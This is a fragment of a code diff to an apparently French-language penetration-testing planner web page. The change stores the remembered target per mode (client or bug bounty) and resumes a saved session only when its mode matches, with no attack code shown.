+  AGT={U:U,T:T,P:P}; try{rememberCible(T);}catch(e){}
   if(SCOPE && !scopeGate(T)) return;
   CATS.forEach(function(cat){ sel[cat.k]=(['recon','disco','auth','leak'].indexOf(cat.k)>-1); }); renderCats(); saveSel();
   var steps=UNIV(U,T), i=0; PLAN=[];
@@ -1717,7 +1749,7 @@ function analyzeStep(id){
   if(r.switchTo){
     var nh=r.switchTo.replace(/^https?:\/\//i,'').replace(/\/.*$/,'');
     document.getElementById('cible').value=nh;
-    try{localStorage.setItem('ag_defi_cible',nh);}catch(e){}
+    try{rememberCible(nh);}catch(e){}
     v.className='verdict ok'; v.innerHTML=esc(r.msg);
     if(typeof LASTGEN==='function'){ setTimeout(LASTGEN,200); } else { setTimeout(genAuto,200); }
     return;
@@ -2297,7 +2329,7 @@ function genFileRead(){
 }
 document.getElementById('cible').addEventListener('keydown',function(e){if(e.key==='Enter')gen();});
 try{ var _qp=new URLSearchParams(location.search); var _qc=_qp.get('cible')||_qp.get('url'); if(_qc) document.getElementById('cible').value=_qc.replace(/^https?:\/\//i,'').replace(/\/.*$/,''); }catch(e){}
-try{ var _lc=localStorage.getItem('ag_defi_cible'); if(_lc && !document.getElementById('cible').value) document.getElementById('cible').value=_lc; }catch(e){}
+try{ var _m0=localStorage.getItem('ag_defi_mode')||'client'; var _lc=localStorage.getItem('ag_defi_cible_'+_m0)||''; if(_lc && !document.getElementById('cible').value) document.getElementById('cible').value=_lc; }catch(e){}
 try{ if(location.protocol.indexOf('http')===0) reloadJobs(); }catch(e){}
 try{ var _sv=localStorage.getItem('ag_scope'); if(_sv){ document.getElementById('scopeJson').value=_sv; loadScope(true); } }catch(e){}
 try{ var _px=JSON.parse(localStorage.getItem('ag_prices')||'null'); if(_px){ if(_px.crit!=null)document.getElementById('pxCrit').value=_px.crit; if(_px.eleve!=null)document.getElementById('pxEleve').value=_px.eleve; if(_px.moyen!=null)document.getElementById('pxMoyen').value=_px.moyen; if(_px.faible!=null)document.getElementById('pxFaible').value=_px.faible; if(_px.report!=null)document.getElementById('pxReport').value=_px.report; if(_px.refonte!=null)document.getElementById('pxRefonte').value=_px.refonte; } var _pu=localStorage.getItem('ag_payurl'); if(_pu)document.getElementById('payUrl').value=_pu; }catch(e){}
@@ -2315,11 +2347,13 @@ try{
 }catch(e){}
 // AUTO-REPRISE au rafraîchissement : si une session existe pour la dernière cible, on régénère sa route + restaure tout.
 try{
-  var _lc2=localStorage.getItem('ag_defi_cible');
+  var _m2=localStorage.getItem('ag_defi_mode')||'client';
+  var _lc2=localStorage.getItem('ag_defi_cible_'+_m2);
   if(_lc2){
     var _root2=_lc2.toLowerCase().replace(/^www\./,'');
     var _ss=localStorage.getItem('ag_state_'+_root2);
-    if(_ss){ var _o=JSON.parse(_ss); var _fn=(_o&&_o.gen)||'genAuto'; setTimeout(function(){ try{ (window[_fn]||window.genAuto)(); }catch(e){} }, 200); }
+    // On ne reprend QUE si l'état sauvé correspond au mode courant (jamais un site client en bug bounty).
+    if(_ss){ var _o=JSON.parse(_ss); var _fn=(_o&&_o.gen)||'genAuto'; var _isBBgen=(_fn==='genBugBounty'); if((_m2==='bb')===_isBBgen){ setTimeout(function(){ try{ (window[_fn]||window.genAuto)(); }catch(e){} }, 200); } }
   }
 }catch(e){}
 </script>
